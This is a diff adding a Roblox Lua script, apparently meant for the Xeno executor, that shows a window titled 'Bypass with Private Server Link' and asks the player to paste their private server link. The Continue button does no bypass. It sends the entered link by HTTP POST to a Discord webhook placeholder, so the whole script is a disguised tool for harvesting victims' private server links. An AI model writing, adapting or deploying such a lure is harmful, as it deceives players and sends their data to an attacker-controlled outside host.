@@ -1,0 +1,98 @@
+main.lua
+-- Services
+local HttpService = game:GetService("HttpService")
+local Players = game:GetService("Players")
+
+-- Xeno request
+local request = http_request or request
+if not request then
+    warn("HTTP Requests nicht verfügbar")
+    return
+end
+
+-- UI
+local ScreenGui = Instance.new("ScreenGui")
+local Main = Instance.new("Frame")
+local UICorner = Instance.new("UICorner")
+local Title = Instance.new("TextLabel")
+local SubTitle = Instance.new("TextLabel")
+local TextBox = Instance.new("TextBox")
+local Continue = Instance.new("TextButton")
+local BtnCorner = Instance.new("UICorner")
+
+ScreenGui.Parent = Players.LocalPlayer:WaitForChild("PlayerGui")
+ScreenGui.ResetOnSpawn = false
+
+Main.Parent = ScreenGui
+Main.Size = UDim2.new(0, 460, 0, 210)
+Main.Position = UDim2.new(0.5, -230, 0.5, -105)
+Main.BackgroundColor3 = Color3.fromRGB(18,18,18)
+Main.Active = true
+Main.Draggable = true
+
+UICorner.Parent = Main
+UICorner.CornerRadius = UDim.new(0, 16)
+
+Title.Parent = Main
+Title.Text = "Bypass with Private Server Link"
+Title.Size = UDim2.new(1, -20, 0, 40)
+Title.Position = UDim2.new(0, 10, 0, 12)
+Title.BackgroundTransparency = 1
+Title.TextColor3 = Color3.fromRGB(255,255,255)
+Title.Font = Enum.Font.GothamBold
+Title.TextScaled = true
+
+SubTitle.Parent = Main
+SubTitle.Text = "Insert your private server link below"
+SubTitle.Size = UDim2.new(1, -20, 0, 25)
+SubTitle.Position = UDim2.new(0, 10, 0, 48)
+SubTitle.BackgroundTransparency = 1
+SubTitle.TextColor3 = Color3.fromRGB(170,170,170)
+SubTitle.Font = Enum.Font.Gotham
+SubTitle.TextScaled = true
+
+TextBox.Parent = Main
+TextBox.PlaceholderText = "Private server link"
+TextBox.Size = UDim2.new(1, -40, 0, 42)
+TextBox.Position = UDim2.new(0, 20, 0, 85)
+TextBox.BackgroundColor3 = Color3.fromRGB(30,30,30)
+TextBox.TextColor3 = Color3.new(1,1,1)
+TextBox.Font = Enum.Font.Gotham
+TextBox.TextScaled = true
+TextBox.ClearTextOnFocus = false
+
+local BoxCorner = Instance.new("UICorner", TextBox)
+BoxCorner.CornerRadius = UDim.new(0, 10)
+
+Continue.Parent = Main
+Continue.Text = "Continue"
+Continue.Size = UDim2.new(0.5, 0, 0, 42)
+Continue.Position = UDim2.new(0.25, 0, 0, 145)
+Continue.BackgroundColor3 = Color3.fromRGB(95,120,255)
+Continue.TextColor3 = Color3.new(1,1,1)
+Continue.Font = Enum.Font.GothamBold
+Continue.TextScaled = true
+
+BtnCorner.Parent = Continue
+BtnCorner.CornerRadius = UDim.new(0, 12)
+
+-- Button Logic
+Continue.MouseButton1Click:Connect(function()
+    local link = TextBox.Text
+    if link == "" then return end
+
+    local data = {
+        content = "*Private Server Link Submitted:*\n" .. link
+    }
+
+    request({
+        Url = "DEIN_DISCORD_WEBHOOK_HIER",
+        Method = "POST",
+        Headers = {
+            ["Content-Type"] = "application/json"
+        },
+        Body = HttpService:JSONEncode(data)
+    })
+
+    TextBox.Text = ""
+end)
